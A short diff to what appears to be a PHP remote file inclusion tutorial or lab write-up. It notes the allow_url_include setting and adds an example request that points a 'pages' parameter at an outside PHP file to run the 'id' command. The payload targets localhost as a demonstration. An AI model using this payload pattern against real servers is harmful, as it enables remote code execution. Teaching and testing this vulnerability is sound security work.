@@ -22,6 +22,7 @@ This is possible with the following flag in the php.ini file:
 `allow_url_include = On`
 
 Here remote file inclusion is used to execute the "id" command:
+`127.0.0.1:9000/index.php?pages=http://127.0.0.1:8000/rfi.php`
 
 <img width="874" alt="image" src="https://user-images.githubusercontent.com/59936853/188971304-8ccf6d56-6476-44fd-a27b-13882d687509.png">
 
